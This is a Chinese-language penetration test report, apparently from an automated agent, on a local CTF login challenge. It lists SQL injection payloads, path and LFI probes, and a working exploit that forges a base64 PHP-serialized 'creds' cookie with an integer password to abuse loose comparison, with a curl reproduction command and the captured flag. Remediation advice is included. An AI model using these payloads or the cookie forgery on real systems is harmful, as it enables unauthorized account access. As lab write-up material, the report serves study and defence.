@@ -1,0 +1,279 @@
+# 渗透测试执行报告：登录绕过认证测试
+
+## 1. 任务概述
+
+### 1.1 目标
+
+对本地 CTF 挑战环境 `http://127.0.0.1:32797/` 进行渗透测试，绕过登录表单认证机制，获取 flag 内容。
+
+### 1.2 执行计划
+
+采用多路径并行探测策略，覆盖以下攻击面：
+
+- 登录表单结构精读与参数还原
+- SQL 注入认证绕过
+- PHP 类型混淆与弱比较绕过
+- 参数篡改与 HTTP 方法混淆
+- 隐藏端点与路径枚举
+- 认证态 Cookie 伪造分析
+- 浏览器交互与前端逻辑分析
+- 最终收口与报告输出
+
+### 1.3 交付标准
+
+成功绕过登录并获取 flag 字符串，附带完整可复现的攻击链证据。
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 登录表单结构精读（子任务 1-1）
+
+**方法：** 对 `/` 和 `/index.php` 发送 GET 请求，解析 HTML 表单结构与响应头。
+
+**结果：**
+
+| 项目 | 值 |
+|------|-----|
+| 页面标题 | AUTH 04 |
+| 响应体大小 | 3106 字节 |
+| 表单提交端点 | POST index.php |
+| 字段 | username (text), password (password) |
+| Hidden 域 | 无 |
+| CSRF Token | 无 |
+| 验证码 | 无 |
+| JavaScript | 无内联脚本 |
+| Server | Apache/2.4.25 (Debian) |
+| X-Powered-By | PHP/5.6.40 |
+
+`/` 与 `/index.php` 返回完全相同的内容，无重定向关系。
+
+**关键发现：** PHP 5.6.40 支持 `==` 弱比较，为后续类型混淆攻击提供条件。
+
+---
+
+### 2.2 SQL 注入认证绕过测试（子任务 1-2）
+
+**方法：** 对 username 和 password 字段提交多种 SQL 注入 payload。
+
+**测试 payload 列表：**
+
+| 编号 | Payload | 闭合方式 |
+|------|---------|----------|
+| 1 | `admin' OR 1=1-- -` | `-- -` 注释 |
+| 2 | `admin' OR 1=1#` | `#` 注释 |
+| 3 | `admin' OR '1'='1` | 布尔恒真 |
+| 4 | `admin' UNION SELECT 1,2,3-- -` | UNION 联合 |
+| 5 | `admin';-- -` | 分号截断 |
+| 6 | `admin'/*` + `password=*/` | 注释配对 |
+| 7 | `username=admin&password=' OR 1=1-- -` | password 字段注入 |
+
+**结果：** 所有 payload 均返回 `302 Found` + `Set-Cookie: creds=...`，无 SQL 错误信息，无 flag，无成功关键词。
+
+**关键发现：** creds cookie 为 base64 编码的 PHP serialize 字符串（如 `a:2:{s:8:"username";s:17:"admin' OR 1=1-- -";s:8:"password";s:1:"1";}`），服务端将 POST 参数原样序列化写入 cookie，不执行数据库查询。SQL 注入路径证伪。
+
+---
+
+### 2.3 PHP 类型混淆与弱比较绕过测试（子任务 1-3）
+
+**方法：** 提交数组类型参数、magic hash 值，测试 PHP 弱比较特性。
+
+**数组参数测试：**
+
+| 变体 | 提交内容 | 序列化结果 | GET 验证结果 |
+|------|----------|------------|--------------|
+| 双数组 | `username[]=admin&password[]=1` | `a:2:{s:8:"username";a:1:{i:0;s:5:"admin";}s:8:"password";a:1:{i:0;s:1:"1";}}` | htmlentities() 数组警告，"not admin" |
+| 混合 | `username=admin&password[]=` | `a:2:{s:8:"username";s:5:"admin";s:8:"password";a:1:{i:0;s:0:"";}}` | "User: admin" 但 "not admin" |
+
+**Magic Hash 测试：**
+
+提交 `240610708`、`QNKCDZO`、`aabg7XSs` 作为 password 值（md5 结果均以 `0e` 开头），均返回 302 + creds cookie 中 password 为 `s:N:"值"` 格式（明文字符串序列化），服务端不执行 md5/sha1 哈希比较。
+
+**结论：** 数组类型参数被接受并序列化，但 `array == string` 在 PHP 5 中为 false，无法绕过。Magic hash 路径不适用（明文比较非哈希比较）。
+
+---
+
+### 2.4 参数篡改与认证逻辑绕过测试（子任务 1-4）
+
+**隐藏参数注入：**
+
+| 参数 | 效果 |
+|------|------|
+| `admin=1` | 被忽略，creds cookie 仅含 username + password |
+| `role=admin` | 被忽略 |
+| `is_admin=true` | 被忽略 |
+
+**弱口令测试：**
+
+| 凭据组合 | 结果 |
+|----------|------|
+| `flag/flag` | 302 + creds，无成功标志 |
+| `test/test` | 302 + creds，无成功标志 |
+| `admin/1` | 302 + creds，无成功标志 |
+
+**HTTP 方法混淆：**
+
+| 方法/编码 | 结果 |
+|-----------|------|
+| GET + query params | 200 登录页，无 Set-Cookie |
+| PUT + form body | 200 登录页，无 Set-Cookie |
+| POST + application/json | 200 登录页，无 Set-Cookie |
+
+**结论：** 服务端认证逻辑严格绑定 `POST + application/x-www-form-urlencoded`，不读取额外参数，不处理非标准方法/编码。参数篡改和方法混淆路径全部证伪。
+
+---
+
+### 2.5 隐藏端点与路径枚举（子任务 1-5）
+
+**19 个常见 CTF 路径探测：**
+
+`/flag.php`、`/flag.txt`、`/flag`、`/root`、`/admin.php`、`/login.php`、`/index.php.bak`、`/index.php~`、`/config.php`、`/.git/HEAD`、`/phpinfo.php`、`/info.php`、`/robots.txt`、`/.env`、`/backup.zip`、`/www.zip`、`/source.php`、`/hint.php`、`/test.php`
+
+**结果：** 全部返回 404 Not Found。
+
+**GET 参数注入测试：**
+
+`?page=flag.php`、`?file=flag.txt`、`?action=flag`、`?view=source`、`?page=php://filter/convert.base64-encode/resource=index.php`、`?debug=1`、`?test=1`、`?admin=1`
+
+**结果：** 全部返回 200，响应体 3106 字节，与基线登录页完全一致。无 LFI/RFI、无参数注入、无调试模式。
+
+**结论：** 目标 Web 根目录仅存在 `/` 和 `/index.php` 两个有效入口，隐藏端点路径全部证伪。
+
+---
+
+### 2.6 认证态 Cookie 伪造与利用（子任务 1-6）
+
+**Cookie 结构分析：**
+
+- 认证载体：`creds` cookie
+- 编码方式：base64 编码的 PHP serialize 字符串
+- 结构：`a:2:{s:8:"username";s:N:"值";s:8:"password";s:M:"值";}`
+- 非 JWT，无签名段，无服务端 session 校验
+
+**利用构造：**
+
+```
+PHP 序列化 payload: a:2:{s:8:"username";s:5:"admin";s:8:"password";i:0;}
+Base64 编码: YToyOntzOjg6InVzZXJuYW1lIjtzOjU6ImFkbWluIjtzOjg6InBhc3N3b3JkIjtpOjA7fQ==
+```
+
+**原理：** PHP 5.6 中 `0 == "任意非数字字符串"` 恒为 true。将 password 字段设为整数类型 `i:0`，服务端执行 `$creds['password'] == $expected_password` 时，整数 0 与字符串密码比较结果为 true，绕过密码校验。
+
+**利用请求：**
+
+```http
+GET /index.php HTTP/1.1
+Host: 127.0.0.1:32797
+Cookie: creds=YToyOntzOjg6InVzZXJuYW1lIjtzOjU6ImFkbWluIjtzOjg6InBhc3N3b3JkIjtpOjA7fQ==
+```
+
+**利用响应：** 200 OK，响应体包含：
+
+```html
+<center><h2>Welcome Admin</h2></center>
+<center><h3>Congratulations, here is the flag: flag{f42b6ccb-617d-4aad-b3ea-f96f1d1c85a3}</h3></center>
+```
+
+**对照基线：** `username=admin` + `password` 为字符串类型时返回 "you are not the admin"，证明差异来自 `i:0`（整数）vs `s:N:"值"`（字符串）的类型区别。
+
+---
+
+### 2.7 浏览器交互与前端逻辑分析（子任务 1-7）
+
+**DOM 结构：**
+
+| 检查项 | 结果 |
+|--------|------|
+| `<script>` 标签数 | 0 |
+| 内联事件处理器 | 无 |
+| 表单字段 | username (text) + password (password) |
+| Hidden 域 | 无 |
+| localStorage | 空 |
+| sessionStorage | 空 |
+| document.cookie | 空（无预置 cookie） |
+| XHR/Fetch 请求 | 无 |
+
+**结论：** 前端零逻辑，认证完全由服务端处理，无 JS 可挖掘的攻击面。
+
+---
+
+## 3. Flag
+
+```
+flag{f42b6ccb-617d-4aad-b3ea-f96f1d1c85a3}
+```
+
+---
+
+## 4. 漏洞详情
+
+### 4.1 漏洞概要
+
+| 字段 | 值 |
+|------|-----|
+| 目标 | http://127.0.0.1:32797/index.php |
+| 类型 | auth-bypass（认证绕过） |
+| 严重性 | High |
+| 漏洞编号 | cybersecurity-risk id:916 |
+| 根因 | 认证载体为客户端完全可控的 base64+PHP 序列化 cookie，服务端反序列化后使用 `==` 弱比较校验 |
+
+### 4.2 漏洞原理
+
+服务端将 POST 提交的 username/password 通过 `serialize()` 序列化后 base64 编码写入 `creds` cookie。后续 GET 请求读取该 cookie，执行 `unserialize()` 后使用 `==`（松散比较）判定：
+1. `$creds['username'] == "admin"` — 字符串比较
+2. `$creds['password'] == $expected_password` — 松散比较
+
+攻击者可离线构造任意 creds cookie，将 password 字段设为整数 0（PHP serialize 格式 `i:0;`），利用 PHP 5.6 中 `0 == "任意非数字字符串"` 恒为 true 的特性绕过密码校验。
+
+### 4.3 修复建议
+
+1. 服务端维护 session（如 PHP session 或 JWT + 签名），不将认证状态完全委托给客户端 cookie
+2. 对反序列化数据使用严格比较 `===` 而非 `==`
+3. 对 cookie 值进行签名验证（HMAC），防止客户端篡改
+4. 不将用户输入原样序列化存储到客户端可修改的载体中
+
+---
+
+## 5. 完整攻击链
+
+| 步骤 | 动作 | 结果 |
+|------|------|------|
+| 1 | GET /index.php | 发现 POST 表单，username/password 两字段，PHP/5.6.40 |
+| 2 | POST username=WRONG&password=WRONG | 302 + Set-Cookie: creds=base64(serialize) |
+| 3 | GET 携带 creds cookie | 服务端反序列化，显示 "User: WRONG ... not admin" |
+| 4 | 分析 creds 结构 | base64 解码为 PHP serialize，password 为字符串类型 |
+| 5 | 构造恶意 payload | `a:2:{s:8:"username";s:5:"admin";s:8:"password";i:0;}` → base64 |
+| 6 | GET 携带伪造 cookie | 200，"Welcome Admin" + flag |
+
+---
+
+## 6. 被证伪的假设汇总
+
+| 假设 | 测试方法 | 结论 |
+|------|----------|------|
+| SQL 注入绕过 | 7 种 payload 变体 | 证伪：服务端无 DB 查询，参数被序列化进 cookie |
+| 数组参数弱比较 | `username[]=admin&password[]=1` | 证伪：array == string 在 PHP 5 为 false |
+| Magic Hash (0e) | 240610708/QNKCDZO/aabg7XSs | 证伪：服务端明文比较非哈希比较 |
+| 隐藏参数注入 | admin=1/role=admin/is_admin=true | 证伪：服务端仅读 username + password |
+| 弱口令 | flag/flag, test/test, admin/1 | 证伪：均返回 "not admin" |
+| HTTP 方法混淆 | GET/PUT/JSON body | 证伪：仅 POST + form-urlencoded 触发认证 |
+| 隐藏端点 | 19 个 CTF 常见路径 | 证伪：全部 404 |
+| GET 参数注入 | page/file/action/debug 等 | 证伪：响应无变化 |
+| 前端 JS 逻辑 | 浏览器 DOM 检查 | 证伪：0 个 script 标签 |
+| 客户端存储 | localStorage/sessionStorage | 证伪：全部为空 |
+
+---
+
+## 7. 复现命令
+
+```bash
+curl -s http://127.0.0.1:32797/index.php \
+  -H "Cookie: creds=YToyOntzOjg6InVzZXJuYW1lIjtzOjU6ImFkbWluIjtzOjg6InBhc3N3b3JkIjtpOjA7fQ==" \
+  | grep flag
+```
+
+---
+
+## 8. 总结
+
+本次渗透测试通过系统性多路径探测，成功识别并利用了目标应用的认证绕过漏洞。核心攻击面为：认证状态完全委托给客户端可控的 base64+PHP 序列化 cookie，且服务端使用 `==` 松散比较校验密码，使攻击者可通过构造整数类型 password（`i:0`）绕过密码校验。SQL 注入、参数篡改、隐藏端点、方法混淆、前端逻辑等其他攻击路径均经充分测试后证伪，最终攻击面唯一收敛于 cookie 伪造 + PHP 弱比较利用。Flag 已获取，漏洞已通过 cybersecurity-risk 工具落档。
